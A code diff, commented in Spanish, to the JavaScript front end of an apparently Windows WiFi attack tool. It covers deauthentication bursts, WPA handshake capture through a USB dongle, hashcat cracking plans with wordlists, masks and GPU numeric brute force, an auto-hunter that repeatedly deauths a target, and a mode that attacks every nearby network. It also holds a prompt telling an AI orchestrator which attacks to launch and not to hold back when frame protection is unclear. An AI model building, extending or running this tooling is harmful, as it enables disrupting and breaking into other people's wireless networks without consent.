@@ -1007,7 +1007,7 @@ window.runAicHandshake = async function (opts) {
   const freq = parseInt(o.freq, 10) || window.channelToFreqMhz(ch);
   const client = String(o.client || '').trim().toLowerCase();
   const macRe = /^[0-9a-f]{2}(:[0-9a-f]{2}){5}$/;
-  const fail = (m) => ({ success: false, message: m, pcap: '', hash22000: '', cracked: '', output: '' });
+  const fail = (m) => ({ success: false, message: m, pcap: '', hash22000: '', cracked: '', output: '', crack_delegated: false, hash_count: 0 });
   if (!macRe.test(bssid)) return fail('BSSID inválido para AIC handshake');
   if (!ssid) return fail('SSID obligatorio para el .22000 de AIC (red oculta: escríbelo)');
   if (!freq) return fail('canal/frecuencia desconocidos: selecciona la red en Escanear');
@@ -1048,28 +1048,47 @@ window.runAicHandshake = async function (opts) {
       (altB ? ' · doble banda: alternativa ' + altB + ' ' + altF + ' MHz (misma SSID)' : ' · sin BSSID en la otra banda'),
       'info');
   if (window._aicBusy) {
-    log('[aic] ya hay una captura AIC en curso; se espera a que termine (no se lanza otra en paralelo).', 'warn');
-    return fail('captura AIC en curso');
+    // P1: en vez de fallar al instante, ESPERAR a que la captura en curso
+    // libere el device (el ataque manual y el cazador AIC compiten por la
+    // unica radio). Con el cazador pausado por el ataque, esto resuelve la
+    // contencion sin "ya hay una captura" en bucle.
+    log('[aic] otra captura AIC en curso; se espera a que termine (máx 120 s)…', 'warn');
+    const waitUntil = Date.now() + 120000;
+    while (window._aicBusy && Date.now() < waitUntil) await new Promise((r) => setTimeout(r, 500));
+    if (window._aicBusy) return fail('captura AIC en curso (timeout esperando a que se libere)');
   }
   window._aicBusy = true;
   try {
     const r = await window.__invoke('aic_handshake', {
       bssid, freq, ssid, client: client || null,
       count: parseInt(o.count, 10) || 8,
-      scanSecs: parseInt(o.scanSecs, 10) || 10,
-      observeSecs: parseInt(o.observeSecs, 10) || 15,
+      scanSecs: parseInt(o.scanSecs, 10) || 8,
+      observeSecs: parseInt(o.observeSecs, 10) || 12,
       altBssid: altB, altFreq: altF || null,
     });
     const msg = (r && r.message) || 'sin mensaje';
     log('[aic] ' + msg, r && r.success ? 'ok' : 'warn');
     if (r && r.hash22000) log('[aic] .22000: ' + r.hash22000, 'info');
-    if (r && r.cracked) log('[aic] .cracked: ' + r.cracked, 'ok');
+    // Solo .cracked OK si el backend lo confirma (success): la ruta .cracked
+    // existe aunque hashcat falle (p.ej. sin backend OpenCL) y quede vacia.
+    if (r && r.success && r.cracked) log('[aic] .cracked: ' + r.cracked, 'ok');
+    // E0-33: el backend ya NO lanza un rockyou suelto. Si hay material real,
+    // el crack lo hace el plan dirigido (keygens → wordlists/reglas → máscaras,
+    // saltando etapas ya agotadas para este AP).
+    if (r && r.crack_delegated && r.hash22000 && (r.hash_count || 0) > 0) {
+      log('[aic] crack delegado al plan dirigido sobre ' + r.hash22000, 'info');
+      // La captura ya terminó: liberar el candado AIC para que otra captura no
+      // espere 120 s mientras corre el plan (CPU/GPU, no radio).
+      window._aicBusy = false;
+      try { await window.autoCrackHandshake(r.hash22000, ssid, bssid); } catch (e) { log('[aic] plan de crack: ' + e, 'warn'); }
+    }
     return r || fail('sin respuesta del backend');
   } catch (e) {
     log('[aic] handshake: ' + e, 'error');
     return fail(String(e));
   } finally {
     window._aicBusy = false;
+    window._aicLastCaptureEnd = Date.now(); // para que doScan espere la re-enumeracion
   }
 };
 
@@ -1140,18 +1159,34 @@ window.stopAicHunter = function () {
 // Pausa temporal mientras hay un ataque manual: NO es un "Detener" del usuario.
 function pauseHunterForAttack() {
   if (window._hunterPaused) return; // simpleAttack deriva a iaAttack: una sola pausa
-  if (!window._hunterActive && !window._hunterRunning) return;
+  const hadNpcap = window._hunterActive || window._hunterRunning;
+  const hadAic = window._aicHuntActive;
+  if (!hadNpcap && !hadAic) return;
   window._hunterActive = false;
   window._hunterStopRequested = true;
   window._hunterGen = (window._hunterGen || 0) + 1; // el ciclo en vuelo no debe seguir TX
-  window._hunterPaused = true;
   if (window._hunterTimer) { clearTimeout(window._hunterTimer); window._hunterTimer = null; }
+  // P1: pausar TAMBIEN el cazador AIC (si no, compite por la unica radio AIC y
+  // el ataque manual se atasca esperando _aicBusy). Se reanuda al terminar.
+  window._hunterPausedAic = hadAic;
+  if (hadAic) window._aicHuntStopRequested = true;
+  window._hunterPaused = true;
   hunterStatus('⏸ pausado por ataque');
-  log('[cazador] PAUSADO durante el ataque; se reanudará al terminar.', 'info');
+  log('[cazador] PAUSADO durante el ataque' + (hadAic ? ' (incluye cazador AIC)' : '') + '; se reanudará al terminar.', 'info');
 }
 function resumeHunterIfPaused() {
   if (!window._hunterPaused) return;
   window._hunterPaused = false;
+  const wasAic = window._hunterPausedAic;
+  window._hunterPausedAic = false;
+  if (wasAic) {
+    const t = window._aicHuntTarget;
+    if (t && t.bssid && window._autoHunt && !window._aicHuntActive && !window._aicBusy) {
+      log('[cazador-aic] reanudando tras el ataque contra ' + t.bssid + '…', 'info');
+      setTimeout(() => window.startAicHunter(t.bssid, t.ssid, t.channel), 1200);
+    }
+    return;
+  }
   const t = window._hunterTarget;
   if (!t || !t.bssid) return;
   log('[cazador] reanudando tras el ataque contra ' + t.bssid + '…', 'info');
@@ -1193,7 +1228,13 @@ async function autoCrackHandshake(hashFile, ssid, bssid) {
       const m = String(p.stdout || '').match(/CRACKED:\s*([^\r\n]+)/);
       log('[auto-crack] ✅ CONTRASEÑA ENCONTRADA: ' + (m ? m[1].trim() : 'ver .cracked'), 'ok');
     } else {
-      log('[auto-crack] plan terminado sin clave (' + ((r && r.stages) || 0) + ' etapas).', 'warn');
+      // E0-33: veredicto honesto con lo que el plan REALMENTE hizo.
+      const out = String((p && p.stdout) || '');
+      const skips = (out.match(/^\[plan\] SKIP /gm) || []).length;
+      const probed = (out.match(/^\[plan\] -- /gm) || []).length;
+      log('[auto-crack] plan terminado sin clave · ' + ((r && r.stages) || 0) + ' etapas: ' +
+          probed + ' probadas, ' + skips + ' omitidas (ya agotadas para este AP u otro motivo).', 'warn');
+      if (skips) log('[auto-crack] window.crackLedgerClear() borra el registro de etapas agotadas si el material cambió.', 'info');
     }
     return p;
   } catch (e) { log('[auto-crack] ' + e, 'error'); return null; }
@@ -1208,6 +1249,97 @@ async function autoCrackHandshake(hashFile, ssid, bssid) {
 }
 
 window.autoCrackHandshake = autoCrackHandshake; // accesible desde la consola/diagnóstico
+
+// E0-33: borra el registro persistente de etapas agotadas por AP
+// (%LOCALAPPDATA%\UIFIPILL\crack_ledger.json). Se usa cuando el material
+// mejora de verdad (wordlist nueva con otro nombre, regla distinta) o para
+// reintentar a mano lo ya agotado.
+window.crackLedgerClear = async function () {
+  try {
+    const r = await window.__invoke('crack_ledger_clear');
+    log('[crack-ledger] ' + ((r && (r.output || r.stderr)) || 'sin respuesta'), r && r.success ? 'ok' : 'warn');
+    return !!(r && r.success);
+  } catch (e) {
+    log('[crack-ledger] ' + e, 'error');
+    return false;
+  }
+};
+
+// E0-34 (C1): fuerza bruta numérica por tandas con control térmico.
+// Antes vivía en un script suelto de %TEMP% (fuera del repo). Ahora es comando
+// backend + botones reales: guarda el avance, enfría la GPU y anota el final
+// en el registro E0-33 para no repetirlo en este AP.
+window.useCrackHashForBruta = function () {
+  const src = valOrEmpty(($('crackx-hash') || {}).value)
+    || valOrEmpty(($('crack-hash') || {}).value)
+    || valOrEmpty(($('ultra-hash') || {}).value);
+  if (!src) { log('[bruta] no hay hash en el crackeador: escríbelo a mano.', 'warn'); return; }
+  $('bruta-hash').value = src;
+  log('[bruta] hash heredado: ' + src, 'info');
+};
+
+window.runBruteforceDigits = async function () {
+  const hashFile = valOrEmpty($('bruta-hash').value);
+  const digits = parseInt(($('bruta-digits') || {}).value, 10) || 0;
+  const hint = $('bruta-hint');
+  if (!hashFile) { log('[bruta] falta el .22000', 'warn'); if (hint) hint.textContent = 'Falta el .22000.'; return false; }
+  if (!(digits >= 8 && digits <= 12)) { log('[bruta] dígitos fuera de 8..12 (una clave WPA tiene ≥8 caracteres)', 'warn'); if (hint) hint.textContent = 'Dígitos: entre 8 y 12.'; return false; }
+  // Veredicto previo honesto: 490 kH/s es la tasa MEDIDA de esta GPU en -m 22000.
+  const keyspace = Math.pow(10, digits);
+  const horas = keyspace / 490000 / 3600;
+  const bssid = valOrEmpty(($('ultra-bssid') || {}).value) || valOrEmpty(($('attack-bssid') || {}).value) || '';
+  const ssid = (window._profile && window._profile.ssid) || valOrEmpty(($('ultra-ssid') || {}).value) || '';
+  if (hint) hint.textContent = `?d×${digits}: ${keyspace.toLocaleString()} candidatas ≈ ${horas < 1 ? Math.round(horas * 60) + ' min' : horas.toFixed(1) + ' h'} de GPU pura (por tandas, con enfriamientos).`;
+  if (!claimAttack('crack_bruteforce')) return false;
+  showProgress(true);
+  setAttackRunning(true, `Fuerza bruta ?d×${digits} por tandas.`);
+  try {
+    const r = await window.__invoke('crack_bruteforce_digits', { hashFile, digits, bssid: bssid || null, ssid: ssid || null });
+    // El backend no relanza un espacio ya agotado para este AP (registro E0-33).
+    if (r && r.already_exhausted) {
+      log('[bruta] ' + (r.message || 'ya agotado'), 'warn');
+      if (hint) hint.textContent = r.message || 'Ya agotado para este AP.';
+      if (currentAttackId === 'crack_bruteforce') currentAttackId = null;
+      setAttackRunning(false);
+      showProgress(false);
+      return false;
+    }
+    // Ya había un `.cracked` antes de empezar: nada que hacer.
+    if (r && r.already_cracked) {
+      log('[bruta] ya crackeado antes: ' + (r.cracked || ''), 'ok');
+      if (hint) hint.textContent = 'Ya crackeado: ' + (r.cracked || '');
+      if (currentAttackId === 'crack_bruteforce') currentAttackId = null;
+      setAttackRunning(false);
+      showProgress(false);
+      return true;
+    }
+    log(`[bruta] lanzada: ${r.chunks_total} tanda(s) de ${r.chunk_keyspace.toLocaleString()}; empieza en la ${r.start_chunk + 1}.`, 'info');
+    return true;
+  } catch (e) {
+    log(`[bruta] ERROR al iniciar: ${e}`, 'error');
+    if (hint) hint.textContent = 'Error: ' + e;
+    if (currentAttackId === 'crack_bruteforce') currentAttackId = null;
+    setAttackRunning(false);
+    showProgress(false);
+    return false;
+  }
+};
+
+window.cancelBruteforceDigits = async function () {
+  try { await window.__invoke('crack_bruteforce_cancel'); } catch (e) { log('[bruta] ' + e, 'warn'); }
+  return window.cancelCurrentAttack();
+};
+
+listen('attack-completed', (event) => {
+  try {
+    const d = event.payload || event || {};
+    if (d.id === 'crack_bruteforce') {
+      const hint = $('bruta-hint');
+      if (hint) hint.textContent = d.stdout || (d.success ? 'Clave encontrada' : 'Sin resultado');
+      log('[bruta] ' + (d.stdout || 'terminado.'), d.success ? 'ok' : 'warn');
+    }
+  } catch {}
+});
 
 function startHunter(bssid, ssid, channel) {
   if (!bssid) { log('[cazador] sin objetivo: no arranca.', 'warn'); return; }
@@ -1478,7 +1610,7 @@ window.huntAllNetworks = async function () {
           continue;
         }
         const r = await window.runAicHandshake({ bssid: n.bssid, ssid: n.ssid, channel: n.channel });
-        if (r && r.hash22000) {
+        if (r && r.success && r.hash22000) {
           ok++;
           log('[cazador-masivo] ⚡ ' + n.ssid + ': .22000 → ' + r.hash22000 + (r.cracked ? ' · .cracked: ' + r.cracked : ''), 'ok');
         } else {
@@ -1617,6 +1749,28 @@ window.doScan = async function () {
     renderHeader(`${ms} ms · ${nets.length} red${nets.length === 1 ? '' : 'es'} encontrada${nets.length === 1 ? '' : 's'}`);
     renderRows(nets);
     if (nets.length === 0) {
+      // P2: tras una captura AIC el dongle vuelve a vendor, pero Windows tarda
+      // unos s en re-enumerar la interfaz WiFi (netsh=0 TRANSITORIO). Esperar y
+      // reintentar netsh antes de saltar al scan USB crudo (RT3070, que aqui no
+      // tiene chip y da exit 1 = ruido enganoso).
+      const sinceCap = window._aicLastCaptureEnd ? (Date.now() - window._aicLastCaptureEnd) : 1e9;
+      if (sinceCap < 20000) {
+        log('[scan] re-enumeracion WiFi tras captura; esperando y reintentando netsh…', 'info');
+        const retryUntil = Date.now() + 12000;
+        while (Date.now() < retryUntil) {
+          await new Promise((r) => setTimeout(r, 1500));
+          try {
+            const rr = await window.__invoke('scan_wifi');
+            const rn = (rr && rr.networks) || [];
+            if (rn.length) {
+              lastNets = [...rn]; syncTargetList(); renderRows(rn);
+              renderHeader(`${ms} ms · ${rn.length} redes encontradas`);
+              $('status-txt').textContent = 'Listo'; $('count-pill').style.display = 'inline';
+              return;
+            }
+          } catch (e) { /* reintento */ }
+        }
+      }
       // Sin límites: netsh ve 0 redes → scan USB crudo automático (hopping 1-13).
       log('netsh ve 0 redes — lanzando escaneo USB crudo automáticamente…', 'info');
       const okUsb = await window.usbRawScan();
@@ -2056,7 +2210,7 @@ window.iaAttack = async function () {
       'NO lances deauth (seria inutil), usa usb_raw_rx como captura alternativa y explica al usuario que conecte el cliente a la BSS 2.4 GHz ' +
       '(sin "-5G") o necesita un adaptador 5 GHz (RTL8812AU/MT7612U). ' +
       'NUNCA uses trigger_handshake: fabrica cliente con clave inventada y su M2 no sirve. No propongas pmkid_probe ni wps_pin. ' +
-      'Si el adaptador es AIC8800D80 (sin monitor), la vía es aic_handshake(bssid, freq en MHz, ssid): deauth + EAPOL + crack en UN paso por WinUSB. ' +
+      'Si el adaptador es AIC8800D80 (sin monitor), la vía es aic_handshake(bssid, freq en MHz, ssid): deauth + EAPOL + .22000 en UN paso por WinUSB (el crack lo hace el plan dirigido). ' +
       'Con material .22000 ve directo a inspect_hash/crack_hash. Termina con restore_managed si activaste monitor.',
       'Para convert_pcap/inspect_hash/crack_hash puedes poner rutas de marcador de posición: el orquestador las sustituirá por los archivos reales generados en cada paso.',
       'Si el PMF no se puede medir, NO bloquees el ataque: usa deauth dirigido a cliente real. Solo MFPR=1 confirmado bloquea. Si no hay clientes, dilo y no fabriques material.',
@@ -2504,7 +2658,7 @@ window.iaDeauthBurst = async function (args) {
 // Fabricaba un cliente con clave inventada → su M2 no es crackeable. El
 // comando `wifi_probe_trigger` ya no está registrado en el backend. La vía
 // medida para un AP sin clientes es deauth a un cliente REAL o, con AIC8800D80,
-// `window.runAicHandshake` (aic_handshake: deauth + EAPOL + crack en 1 paso).
+// `window.runAicHandshake` (aic_handshake: deauth + EAPOL + .22000 en 1 paso; crack = plan dirigido).
 
 // ── E0-25: provocar PMKID con Association Request fabricada (RT3070) ────────
 window.iaPmkidProbe = async function (args) {
@@ -3613,6 +3767,11 @@ window.startAicHunter = function (bssid, ssid, channel) {
   const band = freq >= 4900 ? '5 GHz' : '2.4 GHz';
   window._aicHuntActive = true;
   window._aicHuntStopRequested = false;
+  // Si el cazador se reinicia tras un ataque (maybeStartAutoHunt), ya NO esta
+  // pausado: limpiar _hunterPaused evita que pauseHunterForAttack haga early
+  // return en el siguiente ataque (bug de contencion).
+  window._hunterPaused = false;
+  window._hunterPausedAic = false;
   window._aicHuntTarget = { bssid, ssid, channel };
   log('[cazador-aic] MODO AUTOMÁTICO AIC8800D80: ' + (ssid || '') + ' ' + bssid + ' CH' + channel +
       ' · ' + band + ' (' + freq + ' MHz). Bucle re-deauth + captura hasta M1+M2/PMKID o «Detener».', 'warn');
@@ -3621,16 +3780,18 @@ window.startAicHunter = function (bssid, ssid, channel) {
     // Configurable; por defecto NO infinito. Con una red sin M2/PMKID, parar
     // tras `maxAttempts` intentos honestos en vez de reintentar sin fin (medido
     // 1.0.70: hasta intento #67). `_aicHuntMaxAttempts`/`_aicHuntPauseMs`.
-    const maxAttempts = (typeof window._aicHuntMaxAttempts === 'number' && window._aicHuntMaxAttempts > 0) ? window._aicHuntMaxAttempts : 20;
+    const maxAttempts = (typeof window._aicHuntMaxAttempts === 'number' && window._aicHuntMaxAttempts > 0) ? window._aicHuntMaxAttempts : 8;
     let pauseMs = (typeof window._aicHuntPauseMs === 'number' && window._aicHuntPauseMs >= 0) ? window._aicHuntPauseMs : 5000;
     let attempt = 0;
     try {
       while (!window._aicHuntStopRequested && window._autoHunt) {
-        attempt++;
         // Cambio de objetivo durante la pausa/captura: no seguir contra el anterior.
         const t = window._aicHuntTarget;
         if (t && String(t.bssid).toUpperCase() !== String(bssid).toUpperCase()) break;
+        // Esperar a que se libere el device NO cuenta como intento (medido: la
+        // espera por _aicBusy no debe gastar los maxAttempts).
         if (window._aicBusy) { await sleep(500); continue; } // no pisar otra captura
+        attempt++;
         if (attempt > maxAttempts) {
           log('[cazador-aic] ' + maxAttempts + ' intentos sin material crackeable; se para (no es fallo silencioso). La red no da M1+M2 ni PMKID.', 'warn');
           break;
@@ -3864,10 +4025,11 @@ const m = await window.__invoke('activate_monitor', { ifaceGuid: natGuid, channe
           }
         } else if (aicOnly) {
           // AIC8800D80 sola: monitor Npcap = 0 tramas (medido). La vía real es
-          // `aic_handshake` (deauth + EAPOL + .22000 + hashcat, WinUSB/UAC).
+          // `aic_handshake` (deauth + EAPOL + .22000, WinUSB/UAC); el crack lo
+          // hace después el plan dirigido.
           log('[AIC] Única radio = AIC8800D80 (monitor sin RX medido). Se usa el handshake de 1 paso por WinUSB.', 'warn');
           if (bssid && ssid && ch) {
-            setStage('Handshake AIC (deauth + EAPOL + crack)…', 30);
+            setStage('Handshake AIC (deauth + EAPOL + .22000)…', 30);
             const r = await window.runAicHandshake({ bssid, ssid, channel: ch });
             // Solo heredar el .22000 si hay material real (success + no vacio).
             // Antes se ponia la ruta aunque no se hubiera generado hash y el
@@ -3881,7 +4043,10 @@ const m = await window.__invoke('activate_monitor', { ifaceGuid: natGuid, channe
               // no heredar la ruta; el crack NO debe correr sobre un .22000 vacio
               hashFile = hashFile || '';
             }
-            if (r && r.cracked) cracked = true;
+            // Solo "crackeado" si el backend lo confirma (success). La ruta
+            // .cracked se devuelve aunque hashcat falle (OpenCL ausente) y el
+            // fichero quede vacio: NO debe contar como clave encontrada.
+            if (r && r.success && r.cracked) cracked = true;
             if (!r || !r.success) log('[AIC] sin material en este intento; pulsa Atacar para reintentar (cliente o clientless).', 'warn');
           } else {
             log('[AIC] falta SSID o canal: el handshake de 1 paso necesita ambos (red oculta: escribe el SSID).', 'warn');
@@ -3990,7 +4155,7 @@ const cap = await window.__invoke('native_capture', { ifaceGuid: natGuid, durati
       }
       if (hashFile) {
       setStage('Probando contraseñas (plan dirigido)…', 65);
-      log('[crack] Plan: keygen (si aplica) → máscaras → diccionarios/reglas → PCFG (-a 4, hashcat v8+ si disponible) → candidatas detectadas (p.ej. exports PassGAN/PassGPT en tools/) → externo opcional. Se detiene en .cracked real.', 'info');
+      log('[crack] Plan dirigido: keygen (si aplica) → diccionarios (objetivo + rockyou) → híbridos → máscaras (incl. patrón del SSID) → PCFG (visible pero fuera del plan automático: ~15 h) → candidatas detectadas → externo opcional. Se detiene en .cracked real y no repite etapas ya agotadas para este AP.', 'info');
       currentAttackId = 'crack_plan';
       try {
         await window.iaConfirm('IA: lanzar crack plan en ' + hashFile + ' para ' + (ssid || bssid || 'objetivo') + ' (acción destructiva) — ¿ejecutar?');
@@ -5125,7 +5290,7 @@ window.aicHandshake = async function () {
   if (!macRe.test(bssid)) { set('❌ BSSID inválido.'); return false; }
   if (!ssid) { set('❌ SSID obligatorio para generar el .22000 (red oculta: escríbelo).'); return false; }
   if (client && !macRe.test(client)) { set('❌ Cliente: MAC válida o vacío (vacío = descubre el cliente solo).'); return false; }
-  set('Handshake AIC en un paso: deauth + captura + .22000 + hashcat. Acepta UAC; puede tardar minutos.');
+  set('Handshake AIC en un paso: deauth + captura + .22000. El crack lo hace el plan dirigido. Acepta UAC; puede tardar minutos.');
   log('[aic] handshake 1 paso: ' + bssid + ' ' + freq + 'MHz ssid="' + ssid + '" client=' + (client || '(auto)'), 'warn');
   try {
     const r = await window.__invoke('aic_handshake', {
@@ -5135,9 +5300,13 @@ window.aicHandshake = async function () {
     const lines = [r.message || ''];
     if (r.pcap) lines.push('pcap: ' + r.pcap);
     if (r.hash22000) lines.push('hash: ' + r.hash22000);
-    if (r.cracked) lines.push('.cracked: ' + r.cracked);
+    if (r.success && r.cracked) lines.push('.cracked: ' + r.cracked);
     set((r.success ? '✅ ' : '⚠️ ') + lines.join('\n'));
     log('[aic] ' + (r.message || 'sin mensaje'), r.success ? 'ok' : 'warn');
+    // E0-33: crack delegado al plan dirigido (no rockyou suelto).
+    if (r && r.crack_delegated && r.hash22000 && (r.hash_count || 0) > 0) {
+      await window.autoCrackHandshake(r.hash22000, ssid, bssid);
+    }
     return !!r.success;
   } catch (e) {
     set('❌ ' + e);
